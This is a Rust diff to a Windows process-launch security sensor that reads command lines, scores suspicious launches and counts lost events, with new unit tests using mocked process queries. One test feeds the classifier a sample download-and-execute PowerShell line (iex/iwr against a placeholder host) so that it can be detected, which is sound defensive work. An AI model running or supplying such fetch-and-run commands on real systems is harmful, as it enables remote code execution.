@@ -57,11 +57,15 @@ fn lost() {
     }
 }
 
+fn exact_process(process: ProcessKey) -> bool {
+    process.is_exact() && process.pid != 0 && process.pid & 3 == 0
+}
+
 fn job_from(observation: &Observation, book: Option<&ImageBook>) -> Option<Job> {
     let ObservationKind::ProcessStarted { process, parent, creator, image, .. } = &observation.kind else {
         return None;
     };
-    if !process.is_exact() || process.pid == 0 || process.pid & 3 != 0 || !selected_launch(image) {
+    if !exact_process(*process) || !selected_launch(image) {
         return None;
     }
     let parent_image = creator
@@ -74,7 +78,14 @@ fn job_from(observation: &Observation, book: Option<&ImageBook>) -> Option<Job> 
 
 /// Offers selected *new* launches without waiting for a query or queue capacity.
 pub fn offer(observation: &Observation, book: Option<&ImageBook>) {
-    let Some(job) = job_from(observation, book) else { return };
+    let Some(job) = job_from(observation, book) else {
+        if matches!(&observation.kind, ObservationKind::ProcessStarted { process, image, .. }
+            if selected_launch(image) && !exact_process(*process))
+        {
+            lost();
+        }
+        return;
+    };
     let sender = SENDER.get_or_init(|| Mutex::new(None)).lock().unwrap_or_else(PoisonError::into_inner).clone();
     match sender {
         Some(sender) => {
@@ -197,30 +208,30 @@ fn decode(buffer: &QueryBuffer, used: usize) -> Result<CommandLine, ReadError> {
     // Validate before allocating a UTF-8 copy, so invalid UTF-16 cannot leave a
     // partially decoded copy outside the explicitly scrubbed owner.
     if char::decode_utf16(units.iter().copied()).any(|unit| unit.is_err()) {
-        return Err(ReadError::Skipped("security.command_line_invalid_utf16".into()));
+        return Err(ReadError::Unavailable("security.command_line_invalid_utf16".into()));
     }
     String::from_utf16(units)
         .map(CommandLine)
-        .map_err(|_| ReadError::Skipped("security.command_line_invalid_utf16".into()))
+        .map_err(|_| ReadError::Unavailable("security.command_line_invalid_utf16".into()))
 }
 
 fn read_command_line(query: QueryProcess, expected: ProcessKey) -> Result<CommandLine, ReadError> {
-    if !expected.is_exact() || expected.pid == 0 || expected.pid & 3 != 0 {
-        return Err(ReadError::Skipped("security.command_line_weak_instance".into()));
+    if !exact_process(expected) {
+        return Err(ReadError::Unavailable("security.command_line_weak_instance".into()));
     }
     // SAFETY: the key's PID is canonical; requested access is limited metadata query only.
     let raw = unsafe { OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, false, expected.pid) }
         .map_err(|error| ReadError::Skipped(format!("security.command_line_open_{:08x}", error.code().0 as u32)))?;
     // SAFETY: successful OpenProcess returned a fresh handle owned by this scope.
     let handle = unsafe { OwnedHandle::from_raw(raw) }
-        .ok_or_else(|| ReadError::Skipped("security.command_line_invalid_handle".into()))?;
+        .ok_or_else(|| ReadError::Unavailable("security.command_line_invalid_handle".into()))?;
     if process_key(handle.as_raw(), expected.pid)? != expected {
         return Err(ReadError::Skipped("security.command_line_process_reused".into()));
     }
     let mut capacity = 4096usize;
     for _ in 0..4 {
         if capacity > MAX_COMMAND_BYTES {
-            return Err(ReadError::Skipped("security.command_line_capacity".into()));
+            return Err(ReadError::Unavailable("security.command_line_capacity".into()));
         }
         let mut buffer = QueryBuffer(vec![0usize; capacity.div_ceil(size_of::<usize>())]);
         let mut used = 0;
@@ -249,7 +260,50 @@ fn read_command_line(query: QueryProcess, expected: ProcessKey) -> Result<Comman
         }
         return decode(&buffer, used as usize);
     }
-    Err(ReadError::Skipped("security.command_line_unstable".into()))
+    Err(ReadError::Unavailable("security.command_line_unstable".into()))
+}
+
+fn launch_observation(job: &Job, command_line: Option<&str>) -> Option<Observation> {
+    let mut event = classify_launch(&job.image, job.parent_image.as_deref(), command_line);
+    if event.kind != SecurityEventKind::RecoveryChanged && assess_security(&event, None, false, false).score == 0 {
+        return None;
+    }
+    event.process = Some(job.process);
+    event.reported_utc_ms = Some(job.at.utc_ms);
+    Some(Observation {
+        at: job.at,
+        source: SOURCE,
+        evidence: Evidence::Derived,
+        kind: ObservationKind::Security { event },
+    })
+}
+
+/// Returns whether arguments were enriched, independently of whether their
+/// evidence merited a finding. An exited/protected instance loses enrichment,
+/// not its already observed process start or its exact actor identity.
+fn process_job(ctx: &SensorContext, query: QueryProcess, job: &Job) -> Result<bool, String> {
+    let command = match read_command_line(query, job.process) {
+        Ok(command) => Some(command),
+        Err(ReadError::Skipped(_)) => None,
+        Err(ReadError::Unavailable(reason)) => {
+            lost();
+            return Err(reason);
+        }
+    };
+    let enriched = command.is_some();
+    let observation = launch_observation(job, command.as_ref().map(|command| command.0.as_str()));
+    drop(command);
+    if let Some(observation) = observation {
+        match ctx.tx.try_send(Input::Sensor { source: SOURCE, signal: SensorSignal::Observation(observation) }) {
+            Ok(()) => {}
+            Err(TrySendError::Full(_)) => lost(),
+            Err(TrySendError::Disconnected(_)) => {
+                lost();
+                return Err("security.launch_delivery_disconnected".into());
+            }
+        }
+    }
+    Ok(enriched)
 }
 
 fn pulse(ctx: &SensorContext) {
@@ -288,13 +342,19 @@ pub fn run(ctx: &SensorContext) -> RunEnd {
     ctx.board
         .set(SOURCE, BoardState::Working { detail: "selected launch command metadata; bounded async query".into() });
     let mut alive = Instant::now().checked_sub(Duration::from_secs(1)).unwrap_or_else(Instant::now);
-    let mut partial_reason = String::from("security.sampled");
+    let mut missing_arguments = 0u64;
     loop {
         if ctx.stopping() {
             break;
         }
         if alive.elapsed() >= Duration::from_secs(1) {
             pulse(ctx);
+            ctx.board.set(
+                SOURCE,
+                BoardState::Working {
+                    detail: format!("selected launch metadata; sampled arguments; unavailable={missing_arguments}"),
+                },
+            );
             alive = Instant::now();
         }
         let job = match receiver.recv_timeout(WAIT) {
@@ -310,43 +370,13 @@ pub fn run(ctx: &SensorContext) -> RunEnd {
             lost();
             continue;
         }
-        let command = match read_command_line(query, job.process) {
-            Ok(command) => command,
-            Err(ReadError::Unavailable(reason)) => {
-                lost();
+        match process_job(ctx, query, &job) {
+            Ok(true) => {}
+            Ok(false) => missing_arguments = missing_arguments.saturating_add(1),
+            Err(reason) => {
                 pulse(ctx);
                 return RunEnd::Failed(reason);
             }
-            Err(ReadError::Skipped(reason)) => {
-                lost();
-                if partial_reason != reason {
-                    ctx.signal(SOURCE, SensorSignal::Partial { reason: reason.clone() });
-                    partial_reason = reason;
-                }
-                continue;
-            }
-        };
-        if partial_reason != "security.sampled" {
-            ctx.signal(SOURCE, SensorSignal::Partial { reason: "security.sampled".into() });
-            partial_reason = "security.sampled".into();
-        }
-        let mut event = classify_launch(&job.image, job.parent_image.as_deref(), Some(&command.0));
-        drop(command);
-        if event.kind != SecurityEventKind::RecoveryChanged && assess_security(&event, None, false, false).score == 0 {
-            continue;
-        }
-        event.process = Some(job.process);
-        event.reported_utc_ms = Some(job.at.utc_ms);
-        let observation = Observation {
-            at: job.at,
-            source: SOURCE,
-            evidence: Evidence::Derived,
-            kind: ObservationKind::Security { event },
-        };
-        match ctx.tx.try_send(Input::Sensor { source: SOURCE, signal: SensorSignal::Observation(observation) }) {
-            Ok(()) => {}
-            Err(TrySendError::Full(_)) => lost(),
-            Err(TrySendError::Disconnected(_)) => break,
         }
     }
     pulse(ctx);
@@ -358,7 +388,74 @@ pub fn run(ctx: &SensorContext) -> RunEnd {
 #[cfg(test)]
 mod tests {
     use super::*;
+    use crate::runtime::supervise::Board;
+    use std::sync::Arc;
     static REGISTRATION_TEST: Mutex<()> = Mutex::new(());
+    static QUERY_READS: AtomicU64 = AtomicU64::new(0);
+
+    fn context(capacity: usize) -> (SensorContext, Receiver<Input>) {
+        let (tx, receiver) = sync_channel(capacity);
+        (SensorContext { tx, stop: Arc::new(AtomicBool::new(false)), board: Arc::new(Board::new()) }, receiver)
+    }
+
+    fn own_job() -> Job {
+        use windows::Win32::System::Threading::{GetCurrentProcess, GetCurrentProcessId};
+        // SAFETY: only our live test process is queried; arguments are never executed.
+        let process = process_key(unsafe { GetCurrentProcess() }, unsafe { GetCurrentProcessId() }).unwrap();
+        Job {
+            process,
+            image: "powershell.exe".into(),
+            parent_image: Some("WINWORD.EXE".into()),
+            at: Timestamp::new(1234, 2),
+            offered: Instant::now(),
+        }
+    }
+
+    unsafe extern "system" fn denied_query(_: HANDLE, _: u32, _: *mut c_void, _: u32, _: *mut u32) -> i32 {
+        QUERY_READS.fetch_add(1, Ordering::Relaxed);
+        0xc0000022u32 as i32 // STATUS_ACCESS_DENIED: argument enrichment only.
+    }
+
+    unsafe extern "system" fn terminated_query(_: HANDLE, _: u32, _: *mut c_void, _: u32, _: *mut u32) -> i32 {
+        0xc000010au32 as i32 // STATUS_PROCESS_IS_TERMINATING.
+    }
+
+    unsafe extern "system" fn invalid_query(_: HANDLE, _: u32, _: *mut c_void, _: u32, used: *mut u32) -> i32 {
+        // SAFETY: the query contract supplies a valid writable length pointer.
+        unsafe { used.write(1) };
+        0 // A successful API response with a truncated header is a real problem.
+    }
+
+    unsafe extern "system" fn feature_query(
+        _: HANDLE,
+        _: u32,
+        buffer: *mut c_void,
+        capacity: u32,
+        used: *mut u32,
+    ) -> i32 {
+        // Classifier input only; the text is never launched, downloaded or retained.
+        let units: Vec<u16> =
+            "powershell -EncodedCommand TEST iex (iwr https://example.invalid/test)".encode_utf16().collect();
+        let bytes = size_of::<UnicodeString>() + (units.len() + 1) * 2;
+        // SAFETY: the query contract supplies this writable output pointer.
+        unsafe { used.write(bytes as u32) };
+        if bytes > capacity as usize {
+            return BUFFER_TOO_SMALL;
+        }
+        // SAFETY: this test callback is called only by read_command_line, whose
+        // aligned owned buffer is writable for the advertised capacity.
+        unsafe {
+            let text = buffer.cast::<u8>().add(size_of::<UnicodeString>()).cast::<u16>();
+            std::ptr::copy_nonoverlapping(units.as_ptr(), text, units.len());
+            text.add(units.len()).write(0);
+            buffer.cast::<UnicodeString>().write(UnicodeString {
+                length: (units.len() * 2) as u16,
+                maximum_length: ((units.len() + 1) * 2) as u16,
+                buffer: text as usize,
+            });
+        }
+        0
+    }
 
     fn start(kind: ObservationKind) -> Observation {
         Observation { at: Timestamp::new(1, 2), source: SourceId::KernelProcess, evidence: Evidence::Observed, kind }
@@ -483,5 +580,84 @@ mod tests {
             matches!(read_command_line(query, reused), Err(ReadError::Skipped(reason)) if reason == "security.command_line_process_reused")
         );
         eprintln!("process_execution read-only smoke: own-instance command query succeeded; contents omitted");
+    }
+
+    #[test]
+    fn exited_or_protected_argument_queries_do_not_lose_the_observed_start_or_add_history_noise() {
+        let _serial = REGISTRATION_TEST.lock().unwrap();
+        let job = own_job();
+        let fallback = classify_launch(&job.image, job.parent_image.as_deref(), None);
+        assert_eq!(assess_security(&fallback, None, false, false).score, 0);
+        assert!(launch_observation(&job, None).is_none(), "metadata-only zero-risk starts remain in process history");
+        let (ctx, receiver) = context(64);
+        let before = LOST.load(Ordering::Relaxed);
+        for query in [denied_query as QueryProcess, terminated_query] {
+            assert!(!process_job(&ctx, query, &job).unwrap());
+        }
+        let mut already_gone = own_job();
+        already_gone.process = ProcessKey::new(0xfffffffcu32, 1);
+        assert!(!process_job(&ctx, denied_query, &already_gone).unwrap());
+        assert_eq!(LOST.load(Ordering::Relaxed), before);
+        assert!(receiver.try_recv().is_err(), "no synthetic finding or error health message is emitted");
+        pulse(&ctx);
+        let messages: Vec<_> = receiver.try_iter().collect();
+        assert!(messages.iter().any(|input| matches!(input, Input::Sensor { source: SOURCE,
+            signal: SensorSignal::EventsLost { total } } if *total == before)));
+        assert!(
+            !messages.iter().any(|input| matches!(
+                input,
+                Input::Sensor { signal: SensorSignal::Partial { .. } | SensorSignal::Observation(_), .. }
+            )),
+            "sampled coverage is not replaced by a per-process error"
+        );
+    }
+
+    #[test]
+    fn a_reused_pid_cannot_supply_arguments_or_replace_the_original_actor() {
+        let _serial = REGISTRATION_TEST.lock().unwrap();
+        let mut job = own_job();
+        job.process.created -= 1; // An older observed instance of the currently occupied PID.
+        let original = job.process;
+        QUERY_READS.store(0, Ordering::Relaxed);
+        let (ctx, receiver) = context(64);
+        let before = LOST.load(Ordering::Relaxed);
+        assert!(!process_job(&ctx, denied_query, &job).unwrap());
+        assert_eq!(QUERY_READS.load(Ordering::Relaxed), 0, "creation time is checked before querying arguments");
+        assert_eq!(job.process, original, "the observed instance is never rewritten to the PID's new occupant");
+        assert_eq!(LOST.load(Ordering::Relaxed), before);
+        assert!(receiver.try_recv().is_err());
+    }
+
+    #[test]
+    fn malformed_query_results_and_real_delivery_losses_still_count() {
+        let _serial = REGISTRATION_TEST.lock().unwrap();
+        let job = own_job();
+        let (ctx, events) = context(64);
+        let before = LOST.load(Ordering::Relaxed);
+        assert_eq!(process_job(&ctx, invalid_query, &job), Err("security.command_line_layout_unsupported".into()));
+        assert_eq!(LOST.load(Ordering::Relaxed), before + 1);
+        assert!(events.try_recv().is_err());
+        let (full, _receiver) = context(0);
+        assert!(process_job(&full, feature_query, &job).unwrap());
+        assert_eq!(LOST.load(Ordering::Relaxed), before + 2, "a full delivery queue is a real lost finding");
+        let (closed, receiver) = context(1);
+        drop(receiver);
+        assert_eq!(process_job(&closed, feature_query, &job), Err("security.launch_delivery_disconnected".into()));
+        assert_eq!(LOST.load(Ordering::Relaxed), before + 3);
+        assert!(process_job(&ctx, feature_query, &job).unwrap());
+        let Input::Sensor { source, signal: SensorSignal::Observation(observation) } = events.try_recv().unwrap()
+        else {
+            panic!("a scored launch is still delivered")
+        };
+        assert_eq!(source, SOURCE);
+        let ObservationKind::Security { event } = observation.kind else { unreachable!() };
+        assert_eq!(event.process, Some(job.process));
+        assert_eq!(event.reported_utc_ms, Some(job.at.utc_ms));
+        assert!(event.has(r13_model::SecurityFlag::Encoded));
+        let serialized = serde_json::to_string(&event).unwrap();
+        assert!(
+            !serialized.contains("example.invalid") && !serialized.contains("TEST"),
+            "arguments never enter metadata"
+        );
     }
 }
